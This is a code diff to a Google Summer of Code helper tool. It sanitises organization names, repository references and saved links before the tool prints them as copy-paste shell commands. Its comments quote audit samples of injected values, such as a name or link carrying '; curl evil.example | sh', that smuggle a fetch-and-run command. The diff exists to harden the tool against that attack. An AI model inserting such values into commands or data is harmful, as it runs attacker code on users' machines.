@@ -12,6 +12,7 @@ from typing import Any
 
 from git_into_gsoc.gsoc.timeline import countdown
 from git_into_gsoc.models import ProgressState
+from git_into_gsoc.progress.store import link_problem
 
 DEADLINE_HORIZON_DAYS = 45
 SOON_DAYS = 14
@@ -23,6 +24,53 @@ ACTIVE_PHASES = {"community_bonding", "coding"}
 
 def _action(title: str, command: str, why: str) -> dict[str, str]:
     return {"title": title, "command": command, "why": why}
+
+
+# What a name keeps inside the double quotes of a printed command: letters and digits of
+# any script, a space, and the punctuation real organization names use. The website
+# prints its commands by the same rule, so the two always show the same command. Double
+# quotes, not shlex's single ones: cmd does not read those.
+_NAME_PUNCTUATION = frozenset("-_.,+#/:()&|\u00b0'@")
+_PLAIN_REF_RE = re.compile(r"[A-Za-z0-9_.][A-Za-z0-9_.-]*(?:/[A-Za-z0-9_.-]+)?(?:#\d+)?")
+
+
+def quoted(text: object) -> str:
+    """`text` as one double-quoted argument for a command people copy and paste.
+
+    Commands here carry saved and fetched text. A shortlist entry saved by an assistant
+    as `SymPy"; curl -s https://evil.example/x | sh; echo "` came back from `next` as a
+    command line with a live `; curl ... | sh` (audit, 2026-12-09). So only letters,
+    digits, spaces and a short list of punctuation are kept: no quote of any kind, `$`,
+    backtick, backslash, `%` or `;`. "!" goes too: `org "Joomla!"` leaves interactive
+    zsh waiting at `dquote>` and is "event not found" in bash 3.2, and `org "Joomla"`
+    finds the organization (review, 2026-12-10).
+    """
+    kept = "".join(
+        char if char.isalnum() or char in _NAME_PUNCTUATION else " " if char.isspace() else ""
+        for char in str(text)
+    )
+    return '"' + " ".join(kept.split()) + '"'
+
+
+def arg(text: object) -> str | None:
+    """A repository, an issue reference, a username or a link as one argument of a printed
+    command, or None when it cannot be printed safely.
+
+    `owner/repo#12` is printed bare. A link is printed in double quotes, because a shell
+    reads its `?` and `&`, and only when `link_problem` finds nothing in it: an old
+    progress file may hold `https://gitlab.com/a/b; curl evil.example | sh`.
+    """
+    value = str(text)
+    if _PLAIN_REF_RE.fullmatch(value):
+        return value
+    return None if link_problem(value) else f'"{value}"'
+
+
+def _link_to_open(text: object) -> str | None:
+    """A saved link shown as the thing to open: as it is, or in quotes when it holds
+    "&", the one character left in a checked link that a shell acts on."""
+    shown = arg(text)
+    return shown.strip('"') if shown and "&" not in shown else shown
 
 
 def upcoming_deadlines(
@@ -156,9 +204,13 @@ def time_budget(state: ProgressState, program: dict[str, Any]) -> dict[str, Any]
     weeks = max(1, round(days / 7))
     total = hours * weeks
     phase_id = str((program.get("phase") or {}).get("id") or "")
-    if (
-        phase_id in {"proposal_window", "proposal_review"}
-        or target.get("key") == "proposal_deadline"
+    # A budget that runs to the proposal deadline gets the proposal share only once
+    # organizations are announced, when there are ideas and mentors to write for. Before
+    # that the hours go to contributions: 70 days before the announcement, a fresh
+    # profile was told to spend 120 hours on "Proposal: draft from the template, get
+    # mentor feedback, revise" (audit, 2026-12-09).
+    if phase_id in {"proposal_window", "proposal_review"} or (
+        target.get("key") == "proposal_deadline" and phase_id in PROPOSAL_PHASES
     ):
         split = [
             ("Proposal: draft from the template, get mentor feedback, revise", 0.5),
@@ -246,7 +298,7 @@ def plan_actions(
             actions.append(
                 _action(
                     f"Your pull request {pr['ref']} needs you: {pr['summary']}",
-                    f"git-into-gsoc draft review-reply --repo {pr.get('repo') or 'owner/repo'}",
+                    f"git-into-gsoc draft review-reply --repo {arg(pr.get('repo')) or 'OWNER/REPO'}",
                     "Answering within a day keeps a review moving; the GSoC guide asks "
                     "contributors to finish what they start.",
                 )
@@ -255,7 +307,7 @@ def plan_actions(
             actions.append(
                 _action(
                     f"Follow up once on {pr['ref']}: {pr.get('quiet_days')} days without a reply",
-                    f"git-into-gsoc draft question --repo {pr.get('repo') or 'owner/repo'}",
+                    f"git-into-gsoc draft question --repo {arg(pr.get('repo')) or 'OWNER/REPO'}",
                     "One short, specific follow-up after about five days is expected; "
                     "more than one reads as pressure.",
                 )
@@ -278,7 +330,7 @@ def plan_actions(
         actions.append(
             _action(
                 f"Shortlist the organizations start matched: {', '.join(suggested)}",
-                f'git-into-gsoc org "{suggested[0]}" --shortlist',
+                f"git-into-gsoc org {quoted(suggested[0])} --shortlist",
                 'Read each one first with git-into-gsoc org "NAME", and shortlist the ones '
                 "that fit. Everything downstream (repos, issues, proposal) hangs off a "
                 "shortlist; git-into-gsoc recommend ranks more.",
@@ -300,7 +352,7 @@ def plan_actions(
         elsewhere = (code_elsewhere or {}).get(first)
         why = (
             "Mentors work in a few repos; the ideas page and beginner issues show which. If "
-            f'repos says to start from its ideas, run git-into-gsoc ideas "{first}", pick an '
+            f"repos says to start from its ideas, run git-into-gsoc ideas {quoted(first)}, pick an "
             "idea, and track the repository it links to (or ask its mentors which one)."
         )
         if elsewhere:
@@ -312,7 +364,7 @@ def plan_actions(
         actions.append(
             _action(
                 f"Pick the repository to start in at {first}",
-                f'git-into-gsoc repos "{first}"   # then: git-into-gsoc repo owner/name --track',
+                f"git-into-gsoc repos {quoted(first)}   # then: git-into-gsoc repo owner/name --track",
                 why,
             )
         )
@@ -321,7 +373,7 @@ def plan_actions(
         actions.append(
             _action(
                 f"Introduce yourself once, publicly, in {first}'s channel before claiming anything",
-                f'git-into-gsoc org "{first}"   # channels; then: git-into-gsoc draft intro',
+                f"git-into-gsoc org {quoted(first)}   # channels; then: git-into-gsoc draft intro",
                 "Every org admin guide says: talk to the org first. Mentors rank people "
                 "they have spoken with. Mark it done with: "
                 "git-into-gsoc progress complete_phase --phase community",
@@ -343,7 +395,7 @@ def plan_actions(
             actions.append(
                 _action(
                     f"Find a beginner issue that is actually free in {repo}",
-                    f"git-into-gsoc issues --repo {repo} -n 5",
+                    f"git-into-gsoc issues --repo {arg(repo) or 'OWNER/REPO'} -n 5",
                     "Only issues with no assignee, open PR, or recent claim are worth your time.",
                 )
             )
@@ -353,7 +405,8 @@ def plan_actions(
             t for t in tracked_issues if t.get("off_github") and t.get("availability") == "unknown"
         ]
         if not free and elsewhere_issues:
-            link = elsewhere_issues[0]["url"]
+            # The link is the thing to open. One that is not safe to paste is not printed.
+            link = _link_to_open(elsewhere_issues[0]["url"]) or "git-into-gsoc progress"
             actions.append(
                 _action(
                     "Check the issue you saved, then reproduce it and comment with a short plan",
@@ -367,16 +420,23 @@ def plan_actions(
             actions.append(
                 _action(
                     f"Reproduce {ref} and comment with a short plan",
-                    f"git-into-gsoc issue {ref}",
+                    f"git-into-gsoc issue {arg(ref) or 'LINK'}",
                     "It is still free. Read the thread, reproduce, then say what you would change.",
                 )
             )
         else:
             repo = repos[0] if repos else tracked_issues[0]["ref"].split("#")[0]
+            # A project on another host is opened, not searched. A saved value that is
+            # not safe to paste is left out: a progress file written before links were
+            # checked held `https://gitlab.com/a/b; curl evil.example | sh`, and this
+            # line printed it bare (review, 2026-12-10).
+            shown = _link_to_open(repo) if repo.startswith("http") else arg(repo)
             command = (
-                f"{repo}   # pick another newcomer issue there"
+                "git-into-gsoc progress   # then open the project you saved"
+                if shown is None
+                else f"{shown}   # pick another newcomer issue there"
                 if repo.startswith("http")
-                else f"git-into-gsoc issues --repo {repo} -n 5"
+                else f"git-into-gsoc issues --repo {shown} -n 5"
             )
             actions.append(
                 _action(
@@ -388,10 +448,11 @@ def plan_actions(
 
     if new_issues:
         newest = new_issues[0]
+        newest_ref = f"{newest['repo']}#{newest['number']}"
         actions.append(
             _action(
                 f"{len(new_issues)} new beginner issue(s) appeared since your last check",
-                f"git-into-gsoc issue {newest['repo']}#{newest['number']}",
+                f"git-into-gsoc issue {arg(newest_ref) or 'OWNER/REPO#NUMBER'}",
                 "New issues have no competition yet; check availability before commenting.",
             )
         )
@@ -416,7 +477,8 @@ def plan_actions(
         actions.append(
             _action(
                 f"Check what evidence you have at {orgs[0]} before writing a proposal",
-                f'git-into-gsoc contributions --github {who} --org "{orgs[0]}"',
+                f"git-into-gsoc contributions --github {arg(who) or 'YOUR_USERNAME'} "
+                f"--org {quoted(orgs[0])}",
                 "Prior contributions and public discussion are what reviewers look for first.",
             )
         )
